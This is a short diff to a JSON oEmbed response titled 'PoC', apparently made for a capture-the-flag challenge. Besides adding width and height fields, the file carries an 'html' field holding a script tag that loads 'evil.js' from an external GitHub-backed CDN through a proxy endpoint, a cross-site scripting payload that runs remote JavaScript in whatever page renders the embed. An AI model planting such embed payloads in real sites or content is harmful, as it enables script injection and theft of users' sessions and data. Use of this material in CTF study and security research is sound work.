@@ -3,5 +3,7 @@
   "type": "rich",
   "title": "PoC",
   "provider_name": "PoC",
+  "width": 640,
+  "height": 480,
   "html": "<script src=\"/proxy?url=https://cdn.jsdelivr.net/gh/PSujith-Kumar/nitectf-nitely-poc@main/evil.js\"></script>"
 }
